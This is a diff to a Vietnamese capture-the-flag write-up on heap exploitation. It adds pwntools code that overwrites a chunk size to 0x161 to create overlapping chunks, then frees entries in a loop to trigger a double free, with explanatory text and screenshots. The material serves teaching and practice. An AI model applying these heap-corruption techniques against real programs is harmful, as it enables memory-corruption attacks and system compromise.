@@ -88,6 +88,20 @@ Bây giờ đổi chunk size từ 0x111 thành 0x161 để chunk `description` (
 
 Chunk `description` bây giờ là 0x161 và bao hàm cả chunk `product` sau.
 
+- Script:
+```py
+payload=b'B'*0x18
+payload+=b'\x61\x01'
+for i in range(8):
+    p.sendlineafter(b'choice:',b'4')
+    p.sendlineafter(b'Index:',str(i).encode())
+    p.sendafter(b'name:',str(i).encode()*0x20)
+    p.sendlineafter(b'price:',str(0x10101010).encode())
+    p.sendlineafter(b'score:',str(0x10101010).encode())
+    p.sendafter(b'description:',str(i).encode())
+    p.sendafter(b'manufacturer:',payload)
+```
+
 Bức tranh toàn cảnh sẽ như thế này:
 
 <img width="625" height="841" alt="image" src="https://github.com/user-attachments/assets/93cdfcf3-76dc-4783-a404-a12222308e11" />
@@ -102,8 +116,15 @@ Lý do thực tế của việc ghi đè chunk size thành 0x161 là để thự
 
 Hãy để ý hàm `remove_product()` sẽ `free()` 2 con trỏ là `products[v1]->description` và `products[v1]`.
 
-Mà nãy ta đã gộp `description` overlap lên chunk sau nên nó đã free cả `products[v1]` của index sau.
+Mà nãy ta đã gộp `description` overlap lên chunk sau nên nó đã free cả `products[v1]` của index sau. Lúc này khi chọn index tiếp thao tiếp tục free thì sẽ tạo ra lỗ hổng Double free.
 
+```py
+for i in range(8):
+    p.sendlineafter(b'choice:',b'3')
+    p.sendlineafter(b'Index:',str(i).encode())
+```
+
+<img width="1052" height="392" alt="image" src="https://github.com/user-attachments/assets/c1a12233-3f05-41f4-9193-2e1f2fb2b4df" />
 
 
 
